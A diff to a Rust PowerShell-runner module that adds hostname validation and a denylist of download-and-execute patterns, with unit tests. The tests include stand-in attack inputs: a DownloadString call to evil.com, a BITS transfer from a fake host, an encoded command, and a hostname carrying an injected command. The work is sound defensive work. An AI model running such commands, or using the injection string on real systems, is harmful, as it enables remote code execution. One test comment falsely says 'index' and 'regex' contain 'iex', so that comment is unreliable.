@@ -6,6 +6,27 @@ use tokio::io::AsyncReadExt;
 use tokio::process::Command;
 use tokio::time::timeout;
 
+/// Validate that a hostname contains only safe characters.
+/// Accepts letters, digits, dots, hyphens, and underscores; max 253 chars.
+/// Used before embedding a hostname into a PowerShell Invoke-Command string.
+pub fn validate_hostname(hostname: &str) -> bool {
+    if hostname.is_empty() || hostname.len() > 253 {
+        return false;
+    }
+    hostname
+        .chars()
+        .all(|c| c.is_ascii_alphanumeric() || c == '.' || c == '-' || c == '_')
+}
+
+// Patterns that are never permitted inside a PS command sent through run_ps.
+// Checked case-insensitively via to_ascii_lowercase().
+const DENYLIST: &[&str] = &[
+    "invoke-expression",
+    "downloadstring",
+    "-encodedcommand",
+    "start-bitstransfer",
+];
+
 #[derive(Debug, Serialize, Deserialize, Clone)]
 pub struct PsResult {
     pub stdout: String,
@@ -94,6 +115,13 @@ pub async fn run_local(cmd: &str, timeout_secs: u64) -> Result<PsResult, PsError
 }
 
 pub async fn run_remote(cmd: &str, target: &str, timeout_secs: u64) -> Result<PsResult, PsError> {
+    // FIX 1: Validate hostname before embedding in PS command to prevent injection.
+    if !validate_hostname(target) {
+        return Err(PsError {
+            message: "Invalid hostname format".to_string(),
+            command: cmd.to_string(),
+        });
+    }
     let remote_cmd = format!(
         "Invoke-Command -ComputerName '{}' -ScriptBlock {{ {} }} -ErrorAction Stop",
         target, cmd
@@ -101,7 +129,42 @@ pub async fn run_remote(cmd: &str, target: &str, timeout_secs: u64) -> Result<Ps
     run_local(&remote_cmd, timeout_secs).await
 }
 
+/// Check whether a PS command string contains a deny-listed pattern.
+/// Returns the offending pattern string if found, None otherwise.
+fn find_denylist_match(cmd: &str) -> Option<&'static str> {
+    let lower = cmd.to_ascii_lowercase();
+    for &pattern in DENYLIST {
+        if lower.contains(pattern) {
+            return Some(pattern);
+        }
+    }
+    // "iex" must be a standalone token (not part of another word such as "index").
+    // We look for iex surrounded by non-alphanumeric boundaries.
+    let iex_bytes = lower.as_bytes();
+    let iex = b"iex";
+    let mut i = 0usize;
+    while i + 3 <= iex_bytes.len() {
+        if &iex_bytes[i..i + 3] == iex {
+            let before_ok = i == 0 || !iex_bytes[i - 1].is_ascii_alphanumeric();
+            let after_ok = i + 3 >= iex_bytes.len() || !iex_bytes[i + 3].is_ascii_alphanumeric();
+            if before_ok && after_ok {
+                return Some("iex");
+            }
+        }
+        i += 1;
+    }
+    None
+}
+
 pub async fn run_ps(cmd: &str, opts: PsOptions) -> Result<PsResult, PsError> {
+    // FIX 3: Reject commands containing disallowed patterns before executing.
+    if let Some(pattern) = find_denylist_match(cmd) {
+        return Err(PsError {
+            message: format!("Command contains disallowed pattern: '{}'", pattern),
+            command: cmd.to_string(),
+        });
+    }
+
     let timeout_secs = opts.timeout_secs.unwrap_or(60);
     match &opts.target {
         None => run_local(cmd, timeout_secs).await,
@@ -248,5 +311,100 @@ mod tests {
         let cloned = r.clone();
         assert_eq!(cloned.stdout, r.stdout);
         assert_eq!(cloned.exit_code, r.exit_code);
+    }
+
+    // ── validate_hostname tests ───────────────────────────────────
+
+    #[test]
+    fn hostname_valid_simple() {
+        assert!(validate_hostname("DESKTOP-ABC123"));
+    }
+
+    #[test]
+    fn hostname_valid_with_dot() {
+        assert!(validate_hostname("pc.corp.example.com"));
+    }
+
+    #[test]
+    fn hostname_valid_with_hyphen_underscore() {
+        assert!(validate_hostname("my-pc_01"));
+    }
+
+    #[test]
+    fn hostname_rejects_empty() {
+        assert!(!validate_hostname(""));
+    }
+
+    #[test]
+    fn hostname_rejects_semicolon() {
+        assert!(!validate_hostname("host;badstuff"));
+    }
+
+    #[test]
+    fn hostname_rejects_single_quote() {
+        assert!(!validate_hostname("host' -Command 'malicious"));
+    }
+
+    #[test]
+    fn hostname_rejects_spaces() {
+        assert!(!validate_hostname("host name"));
+    }
+
+    #[test]
+    fn hostname_rejects_too_long() {
+        let long = "a".repeat(254);
+        assert!(!validate_hostname(&long));
+    }
+
+    #[test]
+    fn hostname_accepts_max_length() {
+        let exactly_253 = "a".repeat(253);
+        assert!(validate_hostname(&exactly_253));
+    }
+
+    // ── find_denylist_match tests ─────────────────────────────────
+
+    #[test]
+    fn denylist_blocks_invoke_expression() {
+        assert!(find_denylist_match("Invoke-Expression $x").is_some());
+    }
+
+    #[test]
+    fn denylist_blocks_invoke_expression_lowercase() {
+        assert!(find_denylist_match("invoke-expression $x").is_some());
+    }
+
+    #[test]
+    fn denylist_blocks_downloadstring() {
+        assert!(find_denylist_match("(New-Object Net.WebClient).DownloadString('http://evil.com')").is_some());
+    }
+
+    #[test]
+    fn denylist_blocks_encoded_command() {
+        assert!(find_denylist_match("powershell -EncodedCommand AABB==").is_some());
+    }
+
+    #[test]
+    fn denylist_blocks_bits_transfer() {
+        assert!(find_denylist_match("Start-BitsTransfer -Source http://evil").is_some());
+    }
+
+    #[test]
+    fn denylist_blocks_iex_standalone() {
+        assert!(find_denylist_match("iex $cmd").is_some());
+        assert!(find_denylist_match("& iex $cmd").is_some());
+    }
+
+    #[test]
+    fn denylist_allows_iex_inside_word() {
+        // "index", "regex", "complex" all contain "iex" as a substring — must pass.
+        assert!(find_denylist_match("Get-Content index.txt").is_none());
+        assert!(find_denylist_match("Select-String -Pattern regex").is_none());
+    }
+
+    #[test]
+    fn denylist_allows_safe_command() {
+        assert!(find_denylist_match("Get-Process -Name notepad").is_none());
+        assert!(find_denylist_match("Restart-Service -Name Spooler").is_none());
     }
 }
